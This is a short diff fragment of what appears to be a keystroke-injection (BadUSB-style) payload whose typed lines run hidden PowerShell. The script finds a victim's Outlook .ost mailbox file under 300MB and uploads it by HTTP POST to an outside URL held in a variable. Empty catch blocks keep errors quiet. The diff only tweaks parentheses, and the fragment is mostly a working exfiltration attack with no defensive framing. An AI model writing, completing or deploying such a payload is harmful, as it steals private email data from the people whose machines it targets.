@@ -15,5 +15,5 @@ STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBy
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};Get-ChildItem
 STRING  "$env:LOCALAPPDATA\Microsoft\Outlook" -Filter *.ost -EA 0|Where Length -lt 300MB|Select -First
-STRING  1|ForEach{UD $_.FullName}"
+STRING  1|ForEach{UD ($_.FullName)}"
 ENTER
